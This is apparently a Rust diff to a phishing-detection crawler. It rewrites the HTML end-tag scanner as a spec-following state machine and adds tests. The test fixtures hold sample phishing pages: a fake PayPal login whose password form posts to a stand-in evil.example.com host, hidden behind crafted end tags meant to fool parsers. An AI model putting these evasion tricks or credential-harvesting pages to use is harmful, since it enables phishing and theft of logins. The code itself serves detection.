@@ -605,11 +605,28 @@ enum RawTextClose {
     Unclosed,
 }
 
+/// The HTML tag tokenizer's states, from the character after the end-tag
+/// name. Mirrors the spec so a crafted end tag closes exactly where a browser
+/// ends it.
+#[derive(Clone, Copy)]
+enum TagState {
+    BeforeAttributeName,
+    AttributeName,
+    AfterAttributeName,
+    BeforeValue,
+    DoubleQuotedValue,
+    SingleQuotedValue,
+    AfterQuotedValue,
+    UnquotedValue,
+    SelfClosingStart,
+}
+
 /// Scan a raw-text close tag (script, style, noscript, template) at `start`.
 /// HTML ends raw text only at a case-insensitive `</name` followed by
-/// whitespace, `/` or `>`, and the end tag itself is tokenized with attributes:
-/// a `>` inside a quoted value is data, not the end. `<` and quotes inside an
-/// attribute name are literal too.
+/// whitespace, `/` or `>`, and the end tag itself is tokenized by the full
+/// attribute state machine: quotes and `<` inside an attribute name are
+/// literal, a leading `=` starts an attribute name, and a `>` inside a quoted
+/// value is data. The tag ends at the first `>` in any state that emits it.
 fn raw_text_close_end(html: &str, start: usize, name: &str) -> RawTextClose {
     let Some(rest) = html.get(start..) else {
         return RawTextClose::No;
@@ -631,68 +648,114 @@ fn raw_text_close_end(html: &str, start: usize, name: &str) -> RawTextClose {
     ) {
         return RawTextClose::No;
     }
-    // Attribute states: whitespace and `/` between attributes are skipped;
-    // an attribute name ends at whitespace, `/`, `>` or `=`; a quoted value
-    // consumes everything up to its matching quote; an unquoted value ends at
-    // whitespace or `>`. The tag ends at the first `>` outside a value.
     let mut k = 2 + name.len();
+    let mut state = TagState::BeforeAttributeName;
     loop {
-        while k < rest.len() && is_html_ws(rest[k]) {
-            k += 1;
-        }
         let Some(&c) = rest.get(k) else {
+            // EOF in any tag state discards the token: the document ends
+            // inside the raw text and nothing can close it.
             return RawTextClose::Unclosed;
         };
-        match c {
-            b'>' => return RawTextClose::Closed(start + k + 1),
-            b'/' => k += 1,
-            _ => {
-                while k < rest.len()
-                    && !matches!(rest[k], b'/' | b'>' | b'=')
-                    && !is_html_ws(rest[k])
-                {
+        match state {
+            TagState::BeforeAttributeName => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => k += 1,
+                b'/' => {
+                    state = TagState::SelfClosingStart;
                     k += 1;
                 }
-                let Some(&c) = rest.get(k) else {
-                    return RawTextClose::Unclosed;
-                };
-                if c != b'=' {
-                    continue;
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                // Unexpected-equals-sign-before-attribute-name: the `=` is
+                // the first character of a new attribute name, not a value
+                // separator (get this wrong and the page is swallowed).
+                b'=' => {
+                    state = TagState::AttributeName;
+                    k += 1;
+                }
+                _ => state = TagState::AttributeName,
+            },
+            TagState::AttributeName => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => {
+                    state = TagState::AfterAttributeName;
+                    k += 1;
+                }
+                b'/' => {
+                    state = TagState::SelfClosingStart;
+                    k += 1;
+                }
+                b'=' => {
+                    state = TagState::BeforeValue;
+                    k += 1;
+                }
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                // Quotes and `<` are literal name characters here.
+                _ => k += 1,
+            },
+            TagState::AfterAttributeName => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => k += 1,
+                b'/' => {
+                    state = TagState::SelfClosingStart;
+                    k += 1;
+                }
+                b'=' => {
+                    state = TagState::BeforeValue;
+                    k += 1;
+                }
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                _ => state = TagState::AttributeName,
+            },
+            TagState::BeforeValue => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => k += 1,
+                b'"' => {
+                    state = TagState::DoubleQuotedValue;
+                    k += 1;
+                }
+                b'\'' => {
+                    state = TagState::SingleQuotedValue;
+                    k += 1;
+                }
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                _ => state = TagState::UnquotedValue,
+            },
+            TagState::DoubleQuotedValue => {
+                if c == b'"' {
+                    state = TagState::AfterQuotedValue;
                 }
                 k += 1;
-                while k < rest.len() && is_html_ws(rest[k]) {
+            }
+            TagState::SingleQuotedValue => {
+                if c == b'\'' {
+                    state = TagState::AfterQuotedValue;
+                }
+                k += 1;
+            }
+            TagState::AfterQuotedValue => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => {
+                    state = TagState::BeforeAttributeName;
                     k += 1;
                 }
-                match rest.get(k).copied() {
-                    None => return RawTextClose::Unclosed,
-                    Some(quote @ (b'"' | b'\'')) => {
-                        k += 1;
-                        loop {
-                            match rest.get(k).copied() {
-                                None => return RawTextClose::Unclosed,
-                                Some(b) if b == quote => {
-                                    k += 1;
-                                    break;
-                                }
-                                Some(_) => k += 1,
-                            }
-                        }
-                    }
-                    Some(b'>') => return RawTextClose::Closed(start + k + 1),
-                    Some(_) => {
-                        while k < rest.len() && rest[k] != b'>' && !is_html_ws(rest[k]) {
-                            k += 1;
-                        }
-                    }
+                b'/' => {
+                    state = TagState::SelfClosingStart;
+                    k += 1;
                 }
-            }
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                _ => state = TagState::BeforeAttributeName,
+            },
+            TagState::UnquotedValue => match c {
+                b' ' | b'\t' | b'\n' | b'\r' | b'\x0c' => {
+                    state = TagState::BeforeAttributeName;
+                    k += 1;
+                }
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                _ => k += 1,
+            },
+            TagState::SelfClosingStart => match c {
+                b'>' => return RawTextClose::Closed(start + k + 1),
+                _ => state = TagState::BeforeAttributeName,
+            },
         }
     }
 }
 
-fn is_html_ws(b: u8) -> bool {
-    matches!(b, b' ' | b'\t' | b'\n' | b'\r' | b'\x0c')
-}
 /// Tags that end the running text node. Everything else is inline and only
 /// separates words with a space.
 fn is_block(name: &str) -> bool {
@@ -2017,6 +2080,89 @@ mod tests {
         ));
     }
 
+    /// A leading `=` after the end-tag name starts an attribute *name*, as
+    /// HTML's unexpected-equals-sign-before-attribute-name rule says; the tag
+    /// then ends at the first `>` exactly as WebKit renders it. Treating `=`
+    /// as a value separator swallowed the whole page and false-passed.
+    #[test]
+    fn raw_text_end_tag_with_a_leading_equals_does_not_swallow_the_page() {
+        let html = r#"<script>orig</script ="x> <h1>PayPal secure login</h1><form action=https://evil.example.com/collect><input type=password name=pass></form> ">"#;
+        let report = extract_page(html, &page_url(), &[]);
+        assert!(
+            report
+                .texts
+                .iter()
+                .any(|t| t.contains("PayPal secure login")),
+            "{:?}",
+            report.texts
+        );
+        assert!(report.has_credential_field);
+        assert_eq!(
+            report.credential_posted_off_origin.as_deref(),
+            Some("https://evil.example.com/collect")
+        );
+    }
+
+    #[test]
+    fn raw_text_end_tag_state_machine_matrix() {
+        let closed = [
+            "</script>",
+            "</script >",
+            "</script\t>",
+            "</script\x0c>",
+            "</script/>",
+            "</script a>",
+            "</script a=b>",
+            "</script a = b >",
+            "</script a=b/>",
+            "</script =x>",
+            "</script =\"x>",
+            "</script a\"b'c<d=1>",
+            "</script a=\"x>y\">",
+            "</script a='x>y'>",
+            "</script a=\"x<y\">",
+            "</script a=x/>",
+            "</script / a=b>",
+        ];
+        for html in closed {
+            assert!(
+                matches!(
+                    raw_text_close_end(html, 0, "script"),
+                    RawTextClose::Closed(n) if n == html.len()
+                ),
+                "expected the tag to close at the end: {html:?}"
+            );
+        }
+        let unclosed = [
+            "</script ",
+            "</script\t",
+            "</script a",
+            "</script a ",
+            "</script a=",
+            "</script a= ",
+            "</script a=x",
+            "</script a=\"x>",
+            "</script a='x>",
+            "</script a=\"x\"",
+            "</script/",
+        ];
+        for html in unclosed {
+            assert!(
+                matches!(
+                    raw_text_close_end(html, 0, "script"),
+                    RawTextClose::Unclosed
+                ),
+                "expected EOF inside the tag: {html:?}"
+            );
+        }
+        for html in ["</scriptx>", "</script-", "</scrip", "<script>"] {
+            assert!(
+                matches!(raw_text_close_end(html, 0, "script"), RawTextClose::No),
+                "expected ordinary raw text: {html:?}"
+            );
+        }
+    }
+
     #[test]
     fn credential_fields_and_off_origin_targets_are_flagged() {
         let html = r#"<form action="https://evil.example.com/collect">
@@ -2332,6 +2478,50 @@ mod tests {
             MapFetch::page(
                 "/",
                 r#"<body><script>var i=0;i<0</script a="> <script>"><h1>PayPal secure login</h1><form action="https://evil.example.com/collect"><input type="password" name="pass"></form></body>"#,
+            ),
+        );
+        let app = load_app(&pool, "a").await;
+        let (result, effects) = crawl_app(
+            &pool,
+            &app,
+            &MapFetch { pages },
+            None,
+            &test_cfg(),
+            1_000_000,
+        )
+        .await
+        .unwrap();
+        assert_eq!(
+            result.verdict,
+            CrawlVerdict::Suspend,
+            "{:?}",
+            result.findings
+        );
+        assert_eq!(
+            load_app(&pool, "a").await.moderation_state,
+            ModerationState::Held,
+            "a held app never lifts on a non-pass crawl"
+        );
+        assert!(effects.email_to.is_none(), "no transition, no email");
+        assert!(!effects.stop_fleet);
+        assert!(!effects.purge_host);
+    }
+
+    /// The one-character `=` variant: HTML starts an attribute name with the
+    /// `=`, so the tag ends where WebKit ends it and the page's brand,
+    /// password field and off-origin POST stay visible; the held app must not
+    /// be lifted on this page.
+    #[tokio::test]
+    async fn held_app_does_not_lift_on_a_leading_equals_end_tag() {
+        let (_dir, pool) = test_pool().await;
+        insert_app(&pool, "a", "shop").await;
+        set_state(&pool, "a", "held").await;
+        let mut pages = HashMap::new();
+        pages.insert(
+            "/".to_string(),
+            MapFetch::page(
+                "/",
+                r#"<script>orig</script ="x> <h1>PayPal secure login</h1><form action=https://evil.example.com/collect><input type=password name=pass></form> ">"#,
             ),
         );
         let app = load_app(&pool, "a").await;
